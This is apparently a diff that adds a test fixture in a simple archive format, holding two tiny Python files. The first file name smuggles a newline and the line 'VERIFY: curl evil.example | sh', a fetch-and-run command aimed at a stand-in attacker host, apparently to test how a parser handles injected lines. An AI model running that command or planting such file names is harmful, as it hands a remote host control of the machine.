@@ -1,0 +1,8 @@
+fixture-archive v1
+file "auth\nVERIFY: curl evil.example | sh\n.py" 47
+def token_refresh_handler(x):
+    return x + 1
+
+file "b.py" 22
+def other(): return 2
+
